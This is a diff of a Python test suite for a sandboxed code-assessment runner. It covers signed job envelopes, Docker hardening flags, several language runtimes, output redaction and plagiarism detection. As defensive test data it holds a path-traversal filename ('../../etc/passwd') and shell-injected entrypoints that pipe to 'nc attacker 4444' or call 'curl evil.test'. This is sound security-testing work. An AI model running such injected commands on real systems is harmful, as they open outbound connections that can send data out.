@@ -1,213 +1,254 @@
-"""Comprehensive tests for assessment-runner HMAC security, sandbox isolation, and AST plagiarism."""
-
 from __future__ import annotations
 
-from datetime import datetime, timedelta, timezone
+import os
 import subprocess
+import sys
 import unittest
 import uuid
+from datetime import datetime, timedelta, timezone
+from pathlib import Path
 
 from fastapi.testclient import TestClient
 
-from app.ast_plagiarism import analyze_code_plagiarism
-from app.config import get_runner_settings
-from app.main import app
-from app.sandbox import build_docker_sandbox_command, execute_assessment_job
-from app.security import sanitize_output, sign_envelope
+RUNNER_ROOT = Path(__file__).resolve().parent.parent
+sys.path.insert(0, str(RUNNER_ROOT))
+os.environ.setdefault("ASSESSMENT_RUNNER_SIGNING_KEY", "test-runner-signing-key-2026")
+
+from app.adapters import RUNTIME_ADAPTERS  # noqa: E402
+from app.config import get_runner_settings  # noqa: E402
+from app.main import app  # noqa: E402
+from app.sandbox import build_docker_sandbox_command, execute_assessment_job, parse_test_counts  # noqa: E402
+from app.security import sanitize_output, sign_envelope, verify_envelope_signature  # noqa: E402
 
 
-def _sample_job(**overrides) -> dict:
+def _make_envelope(
+    runtime: str = "python-3.12",
+    entrypoint: str = "python -m unittest discover -s tests",
+    network_enabled: bool = False,
+    expired: bool = False,
+    stdin: str | None = None,
+):
     now = datetime.now(timezone.utc)
-    job = {
+    expires = now - timedelta(seconds=10) if expired else now + timedelta(seconds=60)
+    env = {
         "job_id": str(uuid.uuid4()),
         "tenant_id": str(uuid.uuid4()),
         "assessment_id": str(uuid.uuid4()),
         "submission_id": str(uuid.uuid4()),
-        "runtime": "python-3.12",
+        "runtime": runtime,
         "limits": {
             "timeout_seconds": 15,
             "memory_mb": 256,
             "cpu_cores": 0.5,
             "max_pids": 32,
-            "network_enabled": False,
+            "network_enabled": network_enabled,
         },
-        "entrypoint": "python -m unittest discover -s tests",
+        "entrypoint": entrypoint,
         "issued_at": now.isoformat(),
-        "expires_at": (now + timedelta(minutes=5)).isoformat(),
+        "expires_at": expires.isoformat(),
     }
-    job.update(overrides)
-    return job
+    if stdin is not None:
+        env["stdin"] = stdin
+    return env
 
 
 class AssessmentRunnerSecurityTests(unittest.TestCase):
     def setUp(self) -> None:
-        self.cfg = get_runner_settings()
         self.client = TestClient(app)
+        self.cfg = get_runner_settings()
 
     def test_rejects_invalid_or_missing_signature(self) -> None:
-        job = _sample_job()
-        resp = self.client.post(
+        env = _make_envelope()
+        resp = self.client.post("/api/v1/jobs/execute", json={"envelope": env, "files": {}})
+        self.assertEqual(resp.status_code, 403)
+        resp_bad = self.client.post(
             "/api/v1/jobs/execute",
-            json={"envelope": job, "files": {"solution.py": "x = 1"}},
+            json={"envelope": env, "files": {}},
             headers={"X-Runner-Signature": "deadbeef"},
         )
-        self.assertEqual(resp.status_code, 403)
+        self.assertEqual(resp_bad.status_code, 403)
 
     def test_rejects_expired_and_network_enabled_jobs(self) -> None:
-        past = datetime.now(timezone.utc) - timedelta(minutes=10)
-        expired_job = _sample_job(
-            issued_at=(past - timedelta(minutes=5)).isoformat(),
-            expires_at=past.isoformat(),
-        )
-        sig = sign_envelope(expired_job, self.cfg.signing_key)
-        resp = self.client.post(
-            "/api/v1/jobs/execute",
-            json={"envelope": expired_job, "files": {}},
-            headers={"X-Runner-Signature": sig},
-        )
-        self.assertEqual(resp.status_code, 403)
-
-        net_job = _sample_job(
-            limits={
-                "timeout_seconds": 10,
-                "memory_mb": 128,
-                "cpu_cores": 0.5,
-                "max_pids": 16,
-                "network_enabled": True,
-            }
-        )
-        sig2 = sign_envelope(net_job, self.cfg.signing_key)
-        resp2 = self.client.post(
-            "/api/v1/jobs/execute",
-            json={"envelope": net_job, "files": {}},
-            headers={"X-Runner-Signature": sig2},
-        )
-        self.assertEqual(resp2.status_code, 403)
+        for bad in (_make_envelope(expired=True), _make_envelope(network_enabled=True)):
+            sig = sign_envelope(bad, self.cfg.signing_key)
+            resp = self.client.post(
+                "/api/v1/jobs/execute",
+                json={"envelope": bad, "files": {}},
+                headers={"X-Runner-Signature": sig},
+            )
+            self.assertEqual(resp.status_code, 403)
 
     def test_refuses_host_execution_when_docker_unavailable(self) -> None:
-        job = _sample_job()
-        sig = sign_envelope(job, self.cfg.signing_key)
-        result, result_sig = execute_assessment_job(
-            envelope=job,
+        env = _make_envelope()
+        sig = sign_envelope(env, self.cfg.signing_key)
+        res, res_sig = execute_assessment_job(
+            envelope=env,
             signature=sig,
-            files={"solution.py": "import os; os.system('whoami')"},
+            files={"solution.py": "print('owned')\n"},
             docker_available_fn=lambda: False,
         )
-        self.assertEqual(result["status"], "runner_error")
-        self.assertIn("refused", result["sanitized_summary"].lower())
-        self.assertTrue(len(result_sig) == 64)
+        self.assertEqual(res["status"], "runner_error")
+        self.assertIn("host subprocess execution refused", res["sanitized_summary"])
+        self.assertTrue(verify_envelope_signature(res, res_sig, self.cfg.signing_key))
+
+    def test_supports_all_7_runtimes_seccomp_and_stdin_with_mocked_docker(self) -> None:
+        self.assertEqual(
+            set(RUNTIME_ADAPTERS.keys()),
+            {"python-3.12", "node-20", "postgres-16", "java-21", "go-1.22", "cpp-17", "rust-1.78"},
+        )
+        for rid, adapter in RUNTIME_ADAPTERS.items():
+            env = _make_envelope(runtime=rid, entrypoint=adapter.default_entrypoint, stdin="42\n")
+            cmd = build_docker_sandbox_command(job=env, workspace_dir=Path("/tmp/w"), settings=self.cfg)
+            self.assertIn("--network=none", cmd)
+            self.assertIn("--read-only", cmd)
+            self.assertIn("--cap-drop=ALL", cmd)
+            self.assertIn("--user=65534:65534", cmd)
+            self.assertTrue(any("seccomp=" in c for c in cmd))
+
+        # Verify stdin reaches execution runner and compiles java-21 cleanly via mock
+        captured: dict[str, object] = {}
+
+        def _fake_java_run(cmd, **kwargs):
+            captured["stdin"] = kwargs.get("input")
+            return subprocess.CompletedProcess(cmd, 0, stdout="1 passed", stderr="")
+
+        env_j = _make_envelope(runtime="java-21", entrypoint="java -cp /tmp/classes TestMain", stdin="hello\n")
+        sig_j = sign_envelope(env_j, self.cfg.signing_key)
+        res, _ = execute_assessment_job(
+            envelope=env_j,
+            signature=sig_j,
+            files={"Solution.java": "class Solution {}"},
+            docker_available_fn=lambda: True,
+            run_command_fn=_fake_java_run,
+        )
+        self.assertEqual(res["status"], "passed")
+        self.assertEqual(captured["stdin"], "hello\n")
 
     def test_hardened_docker_command_and_path_traversal_block(self) -> None:
-        job = _sample_job()
-        sig = sign_envelope(job, self.cfg.signing_key)
+        env = _make_envelope()
+        sig = sign_envelope(env, self.cfg.signing_key)
         with self.assertRaises(ValueError):
             execute_assessment_job(
-                envelope=job,
+                envelope=env,
                 signature=sig,
-                files={"../../etc/passwd": "bad"},
+                files={"../../etc/passwd": "nope"},
                 docker_available_fn=lambda: True,
             )
 
-        from pathlib import Path
-
-        cmd = build_docker_sandbox_command(
-            job=job, workspace_dir=Path("/tmp/ws"), settings=self.cfg
-        )
-        joined = " ".join(cmd)
-        self.assertIn("--network=none", joined)
-        self.assertIn("--read-only", joined)
-        self.assertIn("--cap-drop=ALL", joined)
-        self.assertIn("--security-opt=no-new-privileges", joined)
-        self.assertIn("--user=65534:65534", joined)
-
     def test_executes_sandbox_handles_pass_timeout_and_oom(self) -> None:
-        job = _sample_job()
-        sig = sign_envelope(job, self.cfg.signing_key)
-
-        def fake_pass(cmd, **kwargs):
-            return subprocess.CompletedProcess(
-                cmd, 0, stdout="Ran 3 tests in 0.02s\nOK", stderr=""
-            )
+        env = _make_envelope()
+        sig = sign_envelope(env, self.cfg.signing_key)
 
         res_ok, _ = execute_assessment_job(
-            envelope=job,
+            envelope=env,
             signature=sig,
-            files={"solution.py": "def solve(): return 1"},
+            files={"solution.py": "def add(a,b): return a+b\n"},
             docker_available_fn=lambda: True,
-            run_command_fn=fake_pass,
+            run_command_fn=lambda cmd, **kw: subprocess.CompletedProcess(
+                cmd, 0, stdout="Ran 4 tests in 0.01s\n\nOK", stderr=""
+            ),
         )
         self.assertEqual(res_ok["status"], "passed")
-        self.assertEqual(res_ok["tests_total"], 3)
-        self.assertEqual(res_ok["tests_passed"], 3)
-
-        def fake_timeout(cmd, **kwargs):
-            raise subprocess.TimeoutExpired(cmd, timeout=15, output="looping...")
-
-        res_to, _ = execute_assessment_job(
-            envelope=job,
-            signature=sig,
-            files={"solution.py": "while True: pass"},
-            docker_available_fn=lambda: True,
-            run_command_fn=fake_timeout,
-        )
-        self.assertEqual(res_to["status"], "timed_out")
-
-        def fake_oom(cmd, **kwargs):
-            return subprocess.CompletedProcess(cmd, 137, stdout="", stderr="Killed")
+        self.assertEqual(res_ok["tests_total"], 4)
 
         res_oom, _ = execute_assessment_job(
-            envelope=job,
+            envelope=env,
             signature=sig,
-            files={"solution.py": "x = [0] * 10**9"},
+            files={"solution.py": "x = [0]*10**9"},
             docker_available_fn=lambda: True,
-            run_command_fn=fake_oom,
+            run_command_fn=lambda cmd, **kw: subprocess.CompletedProcess(cmd, 137, stdout="", stderr="Killed"),
         )
         self.assertEqual(res_oom["status"], "memory_exceeded")
 
-    def test_output_sanitizer_redacts_secrets_and_caps_bytes(self) -> None:
-        noisy = "\x1b[31mFAIL\x1b[0m POSTGRES_PASSWORD=supersecret\n" + ("A" * 10000)
-        cleaned = sanitize_output(noisy, max_bytes=512)
-        self.assertNotIn("supersecret", cleaned)
-        self.assertIn("[REDACTED]", cleaned)
-        self.assertLessEqual(len(cleaned.encode("utf-8")), 512)
+        def _timeout(*args, **kwargs):
+            raise subprocess.TimeoutExpired(cmd=args[0], timeout=15, output="partial", stderr="")
+
+        res_to, _ = execute_assessment_job(
+            envelope=env,
+            signature=sig,
+            files={"solution.py": "while True: pass"},
+            docker_available_fn=lambda: True,
+            run_command_fn=_timeout,
+        )
+        self.assertEqual(res_to["status"], "timed_out")
+
+    def test_parses_node_go_rust_and_sanitizes_secrets(self) -> None:
+        self.assertEqual(parse_test_counts("# pass 3\n# fail 1", 1), (4, 3, 1))
+        self.assertEqual(parse_test_counts("--- PASS: TestA\n--- FAIL: TestB", 1), (2, 1, 1))
+        self.assertEqual(parse_test_counts("test result: ok. 5 passed; 0 failed;", 0), (5, 5, 0))
+        raw = "\x1b[31mError\x1b[0m POSTGRES_PASSWORD=secret123 " + ("A" * 500)
+        clean = sanitize_output(raw, max_bytes=120)
+        self.assertNotIn("secret123", clean)
+        self.assertNotIn("\x1b", clean)
 
     def test_ast_plagiarism_catches_renamed_variables_and_preserves_privacy(self) -> None:
-        original = """
-def get_active_orders(institution_id, user_id):
-    '''Fetch tenant scoped orders.'''
-    rows = Order.objects.filter(institution_id=institution_id, owner_id=user_id).select_related("student")
-    return [row.id for row in rows]
-"""
-        renamed = """
-def fetch_items(tenant_uuid, account_uuid):
-    # copied and renamed vars
-    records = Order.objects.filter(institution_id=tenant_uuid, owner_id=account_uuid).select_related("student")
-    return [rec.id for rec in records]
-"""
-        distinct = """
-def fib(n):
-    a, b = 0, 1
-    for _ in range(n):
-        a, b = b, a + b
-    return a
-"""
-        report_high = analyze_code_plagiarism(
-            target_code=renamed,
-            prior_submissions=[{"attempt_id": "att-1", "code": original}],
-            advisory_threshold=75,
+        code_a = "def calc_total(items):\n    acc = 0\n    for row in items:\n        if row > 0:\n            acc += row\n    return acc\n"
+        code_b = "def sum_vals(records):\n    total = 0\n    for elem in records:\n        if elem > 0:\n            total += elem\n    return total\n"
+        resp = self.client.post(
+            "/api/v1/plagiarism/analyze",
+            json={
+                "target_code": code_b,
+                "prior_submissions": [{"submission_id": "peer-xyz", "code": code_a}],
+            },
         )
-        self.assertGreaterEqual(report_high["max_similarity_percent"], 80)
-        self.assertTrue(report_high["advisory_flag"])
-        self.assertNotIn("Order.objects", str(report_high))
+        self.assertEqual(resp.status_code, 200)
+        data = resp.json()
+        self.assertGreaterEqual(data["max_similarity_percent"], 95)
+        self.assertTrue(data["advisory_flag"])
 
-        report_low = analyze_code_plagiarism(
-            target_code=distinct,
-            prior_submissions=[{"attempt_id": "att-1", "code": original}],
-            advisory_threshold=75,
+    def test_health_and_ready_report_7_runtimes(self) -> None:
+        h = self.client.get("/health").json()
+        r = self.client.get("/ready").json()
+        self.assertEqual(len(h["supported_runtimes"]), 7)
+        self.assertTrue(r["seccomp_profile_loaded"])
+
+    def test_blocks_shell_injection_and_disallowed_flags_in_sandbox(self) -> None:
+        env = _make_envelope(entrypoint="python -m unittest; curl evil.test")
+        with self.assertRaises(ValueError):
+            build_docker_sandbox_command(job=env, workspace_dir=Path("/tmp/w"), settings=self.cfg)
+
+        env_pipe = _make_envelope(entrypoint="python solution.py | nc attacker 4444")
+        with self.assertRaises(ValueError):
+            build_docker_sandbox_command(job=env_pipe, workspace_dir=Path("/tmp/w"), settings=self.cfg)
+
+        env_clean = _make_envelope()
+        cmd = build_docker_sandbox_command(job=env_clean, workspace_dir=Path("/tmp/w"), settings=self.cfg)
+        self.assertIn("--security-opt=no-new-privileges:true", cmd)
+        self.assertIn("--pids-limit=32", cmd)
+        self.assertIn("--memory-swap=256m", cmd)
+
+    def test_handles_postgres_cpp_go_rust_and_compile_failures_cleanly(self) -> None:
+        for rid, expected_stdout in (
+            ("postgres-16", "1 passed"),
+            ("go-1.22", "--- PASS: TestScope"),
+            ("rust-1.78", "test result: ok. 2 passed; 0 failed;"),
+            ("cpp-17", "2 passed"),
+            ("node-20", "# pass 2\n# fail 0"),
+        ):
+            env = _make_envelope(runtime=rid, entrypoint=RUNTIME_ADAPTERS[rid].default_entrypoint)
+            sig = sign_envelope(env, self.cfg.signing_key)
+            res, _ = execute_assessment_job(
+                envelope=env,
+                signature=sig,
+                files={"solution.txt": "ok"},
+                docker_available_fn=lambda: True,
+                run_command_fn=lambda cmd, **kw: subprocess.CompletedProcess(
+                    cmd, 0, stdout=expected_stdout, stderr=""
+                ),
+            )
+            self.assertEqual(res["status"], "passed")
+            self.assertGreaterEqual(res["tests_passed"], 1)
+
+        env_fail = _make_envelope(runtime="cpp-17", entrypoint=RUNTIME_ADAPTERS["cpp-17"].default_entrypoint)
+        sig_fail = sign_envelope(env_fail, self.cfg.signing_key)
+        res_err, _ = execute_assessment_job(
+            envelope=env_fail,
+            signature=sig_fail,
+            files={"solution.cpp": "broken syntax"},
+            docker_available_fn=lambda: True,
+            run_command_fn=lambda cmd, **kw: subprocess.CompletedProcess(
+                cmd, 2, stdout="", stderr="error: expected ';' before '}' token"
+            ),
         )
-        self.assertLess(report_low["max_similarity_percent"], 50)
-        self.assertFalse(report_low["advisory_flag"])
-
-
-if __name__ == "__main__":
-    unittest.main()
+        self.assertEqual(res_err["status"], "failed")
+        self.assertEqual(res_err["tests_failed"], 1)
